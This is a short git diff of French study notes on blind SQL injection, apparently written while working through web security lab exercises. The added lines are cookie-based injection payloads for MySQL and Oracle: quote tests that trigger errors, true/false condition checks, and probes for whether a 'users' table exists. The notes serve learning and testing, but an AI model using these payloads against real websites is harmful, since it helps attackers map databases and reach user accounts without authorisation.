@@ -97,14 +97,20 @@ Précédemment nous avons trouver 2 colonnes de type chaîne de caractères, alo
 ### Déclencher des réponses conditionnelles
 
 ```
+Cookie: TrackingId=xyz'
+Cookie: TrackingId=xyz''
+
 Cookie: TrackingId=u5YD3PapBcR4lN3e7Tj4'+AND+'1'='1 --> toujours vrai donc le serveur renvoi une réponse
 Cookie: TrackingId=u5YD3PapBcR4lN3e7Tj4'+AND+'1'='2 --> pas vrai, donc le serveur ne renvoi rien
+
+Cookie: TrackingId=xyz'||(SELECT '' FROM dual)||' (Oracle)
 ```
 
 ### Vérifier l'existence d'une table
 
 ```
-TrackingId=xyz'+AND+(SELECT+'a'+FROM+users+LIMIT 1)='a
+TrackingId=xyz'+AND+(SELECT+'a'+FROM+users+LIMIT 1)='a (MySql)
+TrackingId=xyz'||(SELECT '' FROM users WHERE ROWNUM = 1)||' (Oracle)
 ```
 
 ### Vérifier l'existence d'un compte utilisateur
